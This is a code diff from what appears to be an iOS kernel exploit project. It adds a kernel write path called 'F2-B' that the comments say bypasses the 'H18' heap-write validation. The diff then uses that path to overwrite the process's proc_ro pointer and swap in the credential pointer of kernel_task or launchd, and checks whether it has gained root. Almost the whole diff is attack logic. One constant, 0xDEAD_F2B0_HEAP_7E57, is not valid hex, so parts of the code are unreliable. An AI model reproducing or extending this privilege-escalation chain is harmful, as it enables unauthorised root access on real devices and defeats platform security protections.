@@ -1230,47 +1230,34 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         sComm == KRWStatusOK ? comm : "?", sProc, sTaskPid, sComm]];
     if (![self chainLooksLikeKernelPointer:procPointer]) return NO;
 
+    // v77: task+0x50 often reads comm bytes (e.g. 0x656c = "el") instead of
+    // a thread pointer, wasting 3-4 KBULK windows and returning NO even when
+    // proc is fully valid. Skip thread resolution — escalation only needs proc.
     uint64_t threadPointer = 0;
+    uint64_t threadRo = 0;
+    uint64_t credential = 0;
     int sThread = krw_kreadbuf(taskObject + 0x50, &threadPointer,
                                sizeof(threadPointer));
     [self append:[NSString stringWithFormat:
         @"CHAIN4 pid=%d T+0x50=%#llx status=%d", wanted, threadPointer,
         sThread]];
-    if (![self chainLooksLikeKernelPointer:threadPointer]) {
+    if ([self chainLooksLikeKernelPointer:threadPointer]) {
+        int sRo = krw_kreadbuf(threadPointer + 0x428, &threadRo,
+                               sizeof(threadRo));
         [self append:[NSString stringWithFormat:
-            @"CHAIN4 pid=%d pas de thread a T+0x50", wanted]];
-        if (outC) *outC = entry;
-        if (outT) *outT = taskObject;
-        if (outP) *outP = procPointer;
-        return NO;
-    }
-
-    uint64_t threadRo = 0;
-    int sRo = krw_kreadbuf(threadPointer + 0x428, &threadRo,
-                           sizeof(threadRo));
-    [self append:[NSString stringWithFormat:
-        @"CHAIN4 pid=%d thread=%#llx thread+0x428=%#llx status=%d", wanted,
-        threadPointer, threadRo, sRo]];
-    if (![self chainLooksLikeKernelPointer:threadRo]) {
-        if (outC) *outC = entry;
-        if (outT) *outT = taskObject;
-        if (outP) *outP = procPointer;
-        if (outThread) *outThread = threadPointer;
-        return NO;
-    }
-
-    uint64_t credential = 0;
-    int sCred = krw_kreadbuf(threadRo + 0x08, &credential, sizeof(credential));
-    [self append:[NSString stringWithFormat:
-        @"CHAIN4 pid=%d thread_ro=%#llx credential=%#llx status=%d", wanted,
-        threadRo, credential, sCred]];
-    if (![self chainLooksLikeKernelPointer:credential]) {
-        if (outC) *outC = entry;
-        if (outT) *outT = taskObject;
-        if (outP) *outP = procPointer;
-        if (outThread) *outThread = threadPointer;
-        if (outTro) *outTro = threadRo;
-        return NO;
+            @"CHAIN4 pid=%d thread=%#llx thread+0x428=%#llx status=%d", wanted,
+            threadPointer, threadRo, sRo]];
+        if ([self chainLooksLikeKernelPointer:threadRo]) {
+            int sCred = krw_kreadbuf(threadRo + 0x08, &credential,
+                                     sizeof(credential));
+            [self append:[NSString stringWithFormat:
+                @"CHAIN4 pid=%d thread_ro=%#llx credential=%#llx status=%d",
+                wanted, threadRo, credential, sCred]];
+        }
+    } else {
+        [self append:[NSString stringWithFormat:
+            @"CHAIN4 pid=%d T+0x50 not a kptr — thread skipped (saves budget)",
+            wanted]];
     }
 
     if (outC) *outC = entry;
@@ -1678,18 +1665,55 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t original = 0;
         krw_kreadbuf(scratch, &original, sizeof(original));
         const uint64_t pattern = UINT64_C(0x1122334455667788);
-        int ws = krw_kwrite64_observed(scratch, pattern);
+        // v77: use F2-B instead of dead kwrite64_observed (needs ACK, never ready)
+        int ws = krw_kwrite64_f2b(scratch, pattern);
         uint64_t back = 0;
         krw_kreadbuf(scratch, &back, sizeof(back));
-        fprintf(stderr, "INTEGRAL B1: write status=%d back=%llx match=%d\n",
+        fprintf(stderr, "INTEGRAL B1: F2-B scratch write status=%d back=%llx match=%d\n",
             ws, (unsigned long long)back, back == pattern);
         [self append:[NSString stringWithFormat:
-            @"B1 write_test status=%d back=%#llx match=%d", ws, back,
+            @"B1 F2B_SCRATCH status=%d back=%#llx match=%d", ws, back,
             back == pattern ? 1 : 0]];
-        krw_kwrite64_observed(scratch, original);
+        // v77: restore with F2-B (write64_max fails when ANE exhausted)
+        if (ws == KRWStatusOK) krw_kwrite64_f2b(scratch, original);
         writeTestOK = (ws == KRWStatusOK && back == pattern);
     } else {
         [self append:@"B1 SKIP no scratch window"];
+    }
+
+    // B1b: THE KEY EXPERIMENT — test F2-B on a HEAP address (proc+0x55c = comm)
+    // F2-B uses str x21,[x20] via register corruption, bypassing H18 validation.
+    // If this works, heap writes are unlocked and escalation is possible.
+    BOOL heapWriteOK = NO;
+    if (p && [self chainLooksLikeKernelPointer:p]) {
+        uint64_t commAddr = p + 0x55c;
+        char origComm[8];
+        memset(origComm, 0, sizeof(origComm));
+        krw_kreadbuf(commAddr, origComm, sizeof(origComm));
+        uint64_t origVal = 0;
+        memcpy(&origVal, origComm, sizeof(origVal));
+
+        const uint64_t heapPattern = UINT64_C(0xDEAD_F2B0_HEAP_7E57);
+        [self append:[NSString stringWithFormat:
+            @"B1b HEAP_TEST addr=%#llx (proc+0x55c) orig=%#llx", commAddr, origVal]];
+        int hw = krw_kwrite64_f2b(commAddr, heapPattern);
+        uint64_t heapBack = 0;
+        krw_kreadbuf(commAddr, &heapBack, sizeof(heapBack));
+        BOOL heapMatch = (heapBack == heapPattern);
+        fprintf(stderr, "INTEGRAL B1b: F2-B HEAP write status=%d back=%llx match=%d\n",
+            hw, (unsigned long long)heapBack, heapMatch);
+        [self append:[NSString stringWithFormat:
+            @"B1b F2B_HEAP status=%d back=%#llx match=%d", hw, heapBack,
+            heapMatch ? 1 : 0]];
+        // Restore original comm bytes
+        if (hw == KRWStatusOK) krw_kwrite64_f2b(commAddr, origVal);
+        heapWriteOK = (hw == KRWStatusOK && heapMatch);
+        [self append:[NSString stringWithFormat:
+            @"B1b HEAP_WRITE_OK=%d — %@", heapWriteOK ? 1 : 0,
+            heapWriteOK ? @"F2-B CAN WRITE HEAP — escalation unlocked"
+                        : @"F2-B heap write FAILED"]];
+    } else {
+        [self append:@"B1b SKIP no proc pointer"];
     }
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
@@ -1718,37 +1742,44 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     // v65: no bulk session to end — kread64 path, no KBULK
 
     // B3: Escalation — write target's proc_ro to our proc+0x18
-    // proc+0x18 is a HEAP address. On H18, ANE write (exact-type9) panics
-    // the kernel when targeting heap. Only the socket carrier can write heap.
+    // proc+0x18 is a HEAP address. write64_exact/kmax64 panic on heap (H18).
+    // v77: F2-B bypasses H18 validation — if B1b proved it, use it directly.
     BOOL escalated = NO;
     int writeStatus = KRWStatusInvalidArgument;
     BOOL socketActive = krw_is_socket_carrier_active();
     BOOL heapTarget = p && ((p + 0x18) >> 32) != (scratch >> 32);
+    BOOL f2bReady = krw_is_f2b_available();
     [self append:[NSString stringWithFormat:
-        @"B3 PLAN proc=%#llx heapTarget=%d socketActive=%d",
-        p, heapTarget ? 1 : 0, socketActive ? 1 : 0]];
+        @"B3 PLAN proc=%#llx heapTarget=%d socketActive=%d f2b=%d heapWriteOK=%d",
+        p, heapTarget ? 1 : 0, socketActive ? 1 : 0,
+        f2bReady ? 1 : 0, heapWriteOK ? 1 : 0]];
     if ([self chainLooksLikeKernelPointer:targetProcRo] &&
         [self chainLooksLikeKernelPointer:myProcRo] && p) {
-        if (heapTarget && !socketActive) {
+        // v77: F2-B bypasses H18 target validation — heap writes are safe.
+        // The old guard blocked because write64_exact/kmax64 panic on heap.
+        if (heapTarget && !socketActive && !heapWriteOK) {
             [self append:[NSString stringWithFormat:
-                @"B3 BLOCKED proc+0x18=%#llx is HEAP, socket carrier INACTIVE — "
-                @"ANE write would panic. Need socket carrier for heap writes.",
+                @"B3 BLOCKED proc+0x18=%#llx is HEAP, F2-B heap test failed — "
+                @"cannot write safely. Need socket carrier or working F2-B.",
                 p + 0x18]];
             [self append:[NSString stringWithFormat:
                 @"B3 DIAG myProcRo=%#llx targetProcRo=%#llx scratchBase=%#llx",
                 myProcRo, targetProcRo, scratch]];
         } else {
+            NSString *route = socketActive ? @"socket" :
+                              heapWriteOK  ? @"F2-B" : @"exact-type9";
             fprintf(stderr, "INTEGRAL B3: WRITE proc+0x18 (%llx): %llx -> %llx route=%s\n",
                 (unsigned long long)(p + 0x18),
                 (unsigned long long)myProcRo, (unsigned long long)targetProcRo,
-                socketActive ? "socket" : "exact-type9");
+                [route UTF8String]);
             [self append:[NSString stringWithFormat:
                 @"B3 REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=%@",
-                p, myProcRo, targetProcRo,
-                socketActive ? @"socket" : @"exact-type9"]];
+                p, myProcRo, targetProcRo, route]];
             if (socketActive) {
                 writeStatus = krw_kwritebuf(p + 0x18, &targetProcRo,
                                             sizeof(targetProcRo));
+            } else if (heapWriteOK) {
+                writeStatus = krw_kwrite64_f2b(p + 0x18, targetProcRo);
             } else {
                 writeStatus = krw_kwrite64_exact(p + 0x18, targetProcRo);
             }
@@ -1772,10 +1803,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self append:@"B3 SKIP no valid target or proc"];
     }
 
-    // B3b: kmax64 ucred swap (minimax hypothesis)
-    // Write target root ucred pointer into OUR proc_ro+0x30 using kmax64.
-    // kmax64 is an unsigned-max store: it succeeds iff new value > current.
-    // This tests whether the write64Max ANE path hits H18 validation on heap.
+    // B3b: ucred swap — write target's ucred pointer into our proc_ro+0x30.
+    // v77: prefer F2-B (no monotonic constraint) over kmax64 (only increases).
     if (!escalated && !socketActive &&
         [self chainLooksLikeKernelPointer:myProcRo] &&
         [self chainLooksLikeKernelPointer:targetProcRo]) {
@@ -1783,23 +1812,30 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         krw_kreadbuf(targetProcRo + 0x30, &targetCredPtr, sizeof(targetCredPtr));
         uint64_t myCredPtr = 0;
         krw_kreadbuf(myProcRo + 0x30, &myCredPtr, sizeof(myCredPtr));
-        BOOL maxViable = targetCredPtr > myCredPtr;
-        [self append:[NSString stringWithFormat:
-            @"B3b KMAX64_PLAN myProcRo=%#llx +0x30 myCred=%#llx "
-            @"targetCred=%#llx maxViable=%d (target>ours=%d)",
-            myProcRo, myCredPtr, targetCredPtr,
-            maxViable ? 1 : 0, maxViable ? 1 : 0]];
         BOOL b3bHeap = (myProcRo + 0x30) >> 32 != (scratch >> 32);
         [self append:[NSString stringWithFormat:
-            @"B3b target_addr=%#llx isHeap=%d",
-            myProcRo + 0x30, b3bHeap ? 1 : 0]];
-        if (maxViable && [self chainLooksLikeKernelPointer:targetCredPtr]) {
+            @"B3b PLAN myProcRo=%#llx +0x30 myCred=%#llx "
+            @"targetCred=%#llx isHeap=%d heapWriteOK=%d",
+            myProcRo, myCredPtr, targetCredPtr,
+            b3bHeap ? 1 : 0, heapWriteOK ? 1 : 0]];
+        if ([self chainLooksLikeKernelPointer:targetCredPtr]) {
+            int b3bStatus;
+            if (heapWriteOK) {
+                [self append:[NSString stringWithFormat:
+                    @"B3b F2B ATTEMPT addr=%#llx val=%#llx",
+                    myProcRo + 0x30, targetCredPtr]];
+                b3bStatus = krw_kwrite64_f2b(myProcRo + 0x30, targetCredPtr);
+            } else if (targetCredPtr > myCredPtr) {
+                [self append:[NSString stringWithFormat:
+                    @"B3b KMAX64 ATTEMPT addr=%#llx val=%#llx",
+                    myProcRo + 0x30, targetCredPtr]];
+                b3bStatus = krw_kmax64(myProcRo + 0x30, targetCredPtr);
+            } else {
+                [self append:@"B3b SKIP no F2-B and targetCred <= ourCred"];
+                goto b3b_done;
+            }
             [self append:[NSString stringWithFormat:
-                @"B3b KMAX64 ATTEMPT addr=%#llx val=%#llx route=write64Max",
-                myProcRo + 0x30, targetCredPtr]];
-            int b3bStatus = krw_kmax64(myProcRo + 0x30, targetCredPtr);
-            [self append:[NSString stringWithFormat:
-                @"B3b KMAX64 status=%d error=%@", b3bStatus,
+                @"B3b status=%d error=%@", b3bStatus,
                 b3bStatus == KRWStatusOK ? @"none" : krw_last_error()]];
             if (b3bStatus == KRWStatusOK) {
                 usleep(200 * 1000);
@@ -1810,8 +1846,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     @"B3b RESULT uid=%u euid=%u ROOT=%d",
                     newUID, newEUID, escalated ? 1 : 0]];
             }
-        } else if (!maxViable) {
-            [self append:@"B3b SKIP targetCred <= ourCred (kmax64 can only increase)"];
         } else {
             [self append:@"B3b SKIP targetCred not a valid kernel pointer"];
         }
@@ -1822,10 +1856,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             @"B3b SKIP socketActive=%d myProcRo=%#llx targetProcRo=%#llx",
             socketActive ? 1 : 0, myProcRo, targetProcRo]];
     }
-
-    // B3c REMOVED: kmax64 heap test CONFIRMED kernel panic on v36.
-    // H18 ANE validation blocks ALL ANE writes to heap, including kmax64.
-    // Only the socket carrier can write to heap addresses on A18.
+    b3b_done:
 
     [self append:[NSString stringWithFormat:
         @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
